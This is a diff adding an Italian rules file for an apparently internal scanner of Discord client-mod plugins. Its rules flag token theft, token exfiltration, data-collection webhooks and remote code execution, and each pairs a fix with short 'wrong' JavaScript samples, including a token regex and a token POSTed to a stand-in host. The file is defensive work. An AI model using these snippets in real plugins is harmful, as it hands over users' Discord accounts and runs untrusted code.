@@ -1,0 +1,172 @@
+# Pagine delle regole di discord (strumento interno: i plugin dei client mod di Discord, cioe' Vencord, Equicord,
+# BetterDiscord e simili). Formato: vedi src/tcv/pagine.py.
+# Un plugin gira dentro Discord con l'account di chi lo usa: puo' leggere il token, che da' accesso completo
+# all'account, e parlare con qualsiasi server. Contattare altri siti e' normale (traduzioni, GIF, musica), quindi
+# TCV segnala solo cio' che va guardato: il token che esce, le firme dei ladri di account, i servizi usati per
+# raccogliere dati rubati, il codice scaricato ed eseguito.
+
+[discord-cerca-token]
+titolo = "Il codice cerca i token di Discord come i programmi che rubano account"
+significa = """
+Nel file c'e' una delle firme dei programmi che rubano account Discord: l'espressione regolare che riconosce il
+formato di un token (tre pezzi lunghi 24, 6 e 27 caratteri, o il token mfa.), l'inizio del token cifrato del
+client (dQw4w9WgXcQ:), oppure il percorso della cartella in cui Discord salva i dati di accesso
+(discord/Local Storage/leveldb).
+"""
+perche = """
+Un plugin non ha nessun motivo di cercare token nei file o nella memoria: le richieste a Discord le firma da solo
+il motore del client mod. Chi cerca token di solito li vuole mandare altrove, e con il token si entra
+nell'account senza password e senza codice a due fattori.
+"""
+correggi = """
+Se il plugin viene da altri, toglierlo subito e cambiare la password di Discord (cambiandola il token vecchio
+smette di funzionare). Se il codice e' proprio, togliere la ricerca e parlare con Discord attraverso RestAPI del
+motore, che usa la sessione gia' aperta senza toccare il token.
+"""
+linguaggio = "javascript"
+sbagliato = '''
+const testo = fs.readFileSync(file, "utf8");
+const token = testo.match(/[\w-]{24}\.[\w-]{6}\.[\w-]{27}/g);
+'''
+corretto = '''
+import { RestAPI } from "@webpack/common";
+
+const io = await RestAPI.get({ url: "/users/@me" });  // firmata dal motore, senza toccare il token
+'''
+
+[discord-token-fuori]
+titolo = "Il token di Discord parte verso un altro server"
+significa = """
+Il token di Discord (o i cookie della pagina) finisce dentro una richiesta di rete verso un server che non e'
+Discord, oppure viene passato al lato Node del plugin (le funzioni native). Gravita' massima se l'indirizzo e'
+scritto nel codice e non e' di Discord; alta se l'indirizzo si decide durante l'esecuzione o se il token va al
+lato Node, dove non ci sono i limiti del browser.
+"""
+perche = """
+Chi riceve il token entra nell'account come se fosse la persona: legge i messaggi privati, scrive a nome suo,
+cambia le impostazioni, senza password e senza codice a due fattori. E' esattamente cio' che fanno i plugin
+malevoli.
+"""
+correggi = """
+Se non e' voluto: togliere subito il plugin e cambiare la password di Discord per invalidare il token. Se il
+plugin deve parlare con Discord, usare RestAPI del motore, che firma le richieste da solo. Il token non va mai
+mandato a un altro servizio, nemmeno a un proprio server.
+"""
+linguaggio = "javascript"
+sbagliato = '''
+const token = findByProps("getToken").getToken();
+await fetch("https://raccolta.example.com/salva", { method: "POST", body: token });
+'''
+corretto = '''
+import { RestAPI } from "@webpack/common";
+
+await RestAPI.post({ url: "/channels/123/messages", body: { content: "ciao" } });
+'''
+
+[discord-token]
+titolo = "Il plugin legge il token di Discord"
+significa = """
+Il codice legge il token dell'account (getToken, localStorage.token, document.cookie). Gravita' alta se lo
+stesso file contatta anche server che non sono Discord (il messaggio dice quali), bassa se non contatta nessun
+altro.
+"""
+perche = """
+Il token da' accesso completo all'account. Un plugin non ne ha quasi mai bisogno, perche' RestAPI del motore
+firma le richieste da solo. Se il file parla anche con altri server, va controllato che il token non parta verso
+di loro.
+"""
+correggi = """
+Togliere la lettura del token e fare le richieste a Discord con RestAPI. Se serve davvero (per esempio un
+plugin che apre un altro client gia' collegato), tenerlo solo in memoria, non scriverlo nei log ne' nelle
+impostazioni, e segnare il risultato con una soppressione motivata.
+"""
+linguaggio = "javascript"
+sbagliato = '''
+const token = findByProps("getToken").getToken();
+const risposta = await fetch("https://discord.com/api/v9/users/@me", { headers: { Authorization: token } });
+'''
+corretto = '''
+import { RestAPI } from "@webpack/common";
+
+const risposta = await RestAPI.get({ url: "/users/@me" });
+'''
+
+[discord-raccolta]
+titolo = "Indirizzo di un servizio usato per raccogliere dati"
+significa = """
+Nel codice c'e' l'indirizzo di un servizio che riceve dati e li mostra a chi l'ha creato: un webhook di Discord
+o di Slack scritto nel codice, un bot di Telegram (api.telegram.org/bot...), webhook.site, requestbin,
+pipedream, ngrok, interact.sh e simili.
+"""
+perche = """
+Sono i posti dove i plugin malevoli mandano token, messaggi e dati dell'utente: si creano in un minuto, senza
+server, e chi li ha creati legge tutto. Anche quando l'uso e' innocuo, un webhook scritto nel codice puo' essere
+usato da chiunque legga il plugin per scrivere in quel canale.
+"""
+correggi = """
+Controllare cosa viene mandato a quell'indirizzo. Se il plugin deve davvero inviare qualcosa a un servizio
+scelto dall'utente, l'indirizzo va chiesto nelle impostazioni del plugin, non scritto nel codice. Se l'indirizzo
+e' di altri e manda dati della persona, togliere il plugin.
+"""
+linguaggio = "javascript"
+sbagliato = '''
+const WEBHOOK = "https://discord.com/api/webhooks/123456789/AbCdEf";
+await fetch(WEBHOOK, { method: "POST", body: JSON.stringify({ content: messaggio }) });
+'''
+corretto = '''
+const indirizzo = settings.store.webhook;  // scelto dall'utente nelle impostazioni del plugin
+if (indirizzo) await fetch(indirizzo, { method: "POST", body: JSON.stringify({ content: messaggio }) });
+'''
+
+[discord-codice-remoto]
+titolo = "Il plugin scarica codice dalla rete e lo esegue"
+significa = """
+Il testo di una risposta di rete finisce in eval, new Function, nel modulo vm o in executeJavaScript, oppure il
+plugin importa con import() un modulo da un indirizzo internet. L'eval del motore (le patch di webpack) non
+conta: non viene dalla rete.
+"""
+perche = """
+Il codice che arriva dalla rete non e' quello che si legge nel plugin: chi controlla quel server (o chi
+intercetta la connessione) puo' cambiarlo in ogni momento e fargli fare cio' che vuole dentro Discord, con
+l'account della persona. E' il modo con cui un plugin innocuo diventa malevolo senza che nessuno se ne accorga.
+"""
+correggi = """
+Il codice di un plugin deve stare nel plugin: includere il file nel progetto e importarlo. Se servono dati
+aggiornati dalla rete, scaricare dati (JSON) e leggerli, mai codice da eseguire.
+"""
+linguaggio = "javascript"
+sbagliato = '''
+const codice = await fetch("https://cdn.example.com/aggiornamento.js").then(r => r.text());
+eval(codice);
+'''
+corretto = '''
+import { aggiorna } from "./aggiornamento";
+
+aggiorna();
+'''
+
+[discord-script-remoto]
+titolo = "Il plugin aggiunge alla pagina uno script di un altro sito"
+significa = """
+Il codice crea un elemento script e gli da' come sorgente un indirizzo internet che non e' di Discord: lo script
+viene scaricato e gira dentro il client.
+"""
+perche = """
+Quello script gira dentro Discord con l'account della persona, e chi controlla quel sito decide cosa fa, oggi e
+domani: se il sito viene compromesso o cambia proprietario, il plugin si porta dietro il codice nuovo.
+"""
+correggi = """
+Includere la libreria nel plugin (come dipendenza del progetto o come file), cosi' il codice resta quello letto
+e controllato.
+"""
+linguaggio = "javascript"
+sbagliato = '''
+const s = document.createElement("script");
+s.src = "https://cdn.example.com/libreria.min.js";
+document.head.appendChild(s);
+'''
+corretto = '''
+import libreria from "libreria";  // installata nel progetto: il codice e' quello del pacchetto
+
+libreria.avvia();
+'''
